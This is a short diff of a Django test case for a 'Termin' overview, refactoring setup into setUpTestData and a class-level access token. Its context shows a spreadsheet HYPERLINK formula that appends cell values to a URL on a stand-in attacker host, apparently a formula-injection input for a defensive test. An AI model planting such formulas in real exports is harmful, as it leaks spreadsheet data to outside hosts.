@@ -25,7 +25,8 @@ FORMULA = '=HYPERLINK("https://evil.example/?"&T4&U4,"Details")'
 
 
 class TerminOverviewFormulaTestCase(TestCase):
-    def setUp(self):
+    @classmethod
+    def setUpTestData(cls):
         application = Application.objects.create(
             name="test-client",
             client_type=Application.CLIENT_CONFIDENTIAL,
@@ -38,7 +39,7 @@ class TerminOverviewFormulaTestCase(TestCase):
                 content_type__app_label="ludwigsburgalpin", codename="view_termin"
             )
         )
-        self.token = AccessToken.objects.create(
+        cls.token = AccessToken.objects.create(
             user=viewer,
             application=application,
             token="tok-{}".format(uuid.uuid4().hex),
